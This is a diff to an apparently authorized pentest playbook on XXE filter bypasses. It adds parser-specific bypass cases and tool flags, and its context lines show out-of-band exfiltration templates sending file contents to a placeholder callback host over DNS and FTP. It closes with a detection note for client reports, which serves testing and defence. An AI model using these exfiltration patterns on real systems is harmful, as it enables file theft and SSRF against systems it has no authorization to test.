@@ -37,6 +37,7 @@ The last one is the strongest: the dangerous tokens live in *your* DTD, so a WAF
 | HTTP egress firewalled, DNS allowed | DNS-label exfil (`%file;.<id>.oast.site`) |
 | HTTP egress firewalled, FTP allowed | FTP OOB (`ftp://<id>.oast.site:2121/%file;`) — also carries longer payloads than DNS |
 | all outbound blocked | **local DTD reuse** (see `arsenal.md` §6) — zero egress, leak via parser error |
+| libxml2 2.13+ consumer (lxml, Nokogiri, xmllint) built without its HTTP client: entities resolve but no HTTP callback | error-based or local DTD before concluding "not vulnerable" |
 
 ## 4. DOCTYPE-node filters that run *after* parse — defeats SAST/DOM allowlists
 
@@ -84,11 +85,13 @@ General entities can't be nested the way OOB exfil needs, and some parsers forbi
 | external **general** entities off, parameter entities still processed | param-entity OOB (most libxml2 defaults historically allowed this) |
 | `disallow-doctype-decl` **not** set but resolver present | XInclude, or a schema/XSD `schemaLocation` SSRF |
 | DTD allowed, network off | local-DTD-reuse error exfil |
+| `disallow-doctype-decl` set, but XSD validation resolves `schemaLocation` | external schema fetch → XXE/SSRF (GeoTools `gt-xsd-core`, CVE-2025-30220) |
+| Python app on lxml 5.x hardened `XMLParser()`, but streaming via `iterparse()` / `ETCompatXMLParser()` | those two still resolved external entities by default until lxml 6.1.0 (CVE-2026-41066) |
 | `.NET` `XmlResolver=null` but legacy `XmlDocument` path exists | find the un-hardened parse path (file import vs. API body) — CVE-2024-30043 was a *second* parse path |
 
 ## 9. sqlmap-style automation note
 
-There is no single XXE tamper framework; use **XXEinjector** (`--oob`, `--enumports`, brute `--path`) for file read/OOB, **Burp Collaborator** for the callback channel, and craft the encoding/scheme bypass by hand against the observed block. Fingerprint the parser (error strings: `libxml`, `org.apache.xerces`, `System.Xml`, `expat`) before choosing a bypass.
+There is no single XXE tamper framework; use **XXEinjector** (Ruby `XXEinjector.rb` or Python 3 `XXEinjector.py`; `--oob`, `--enumports`, `--localdtd`, brute `--path`) for file read/OOB, **Burp Collaborator** for the callback channel, and craft the encoding/scheme bypass by hand against the observed block. Fingerprint the parser (error strings: `libxml`, `org.apache.xerces`, `System.Xml`, `expat`) before choosing a bypass.
 
 ## Detection note (for the report)
 Every bypass leaves a tell: charset/`Content-Type` mismatch (encoding bypass), outbound DNS/HTTP/FTP from the app host right after an XML/upload parse (OOB), parser errors citing external URIs (error-based), uploads of SVG/OOXML/PDF that contain a DOCTYPE, and reads of `/etc/passwd`/app config by the web process. The bypass succeeding silently — a callback with no corresponding block in the WAF log — *is* the finding; tie it to what the client's WAF/egress controls did or didn't catch.
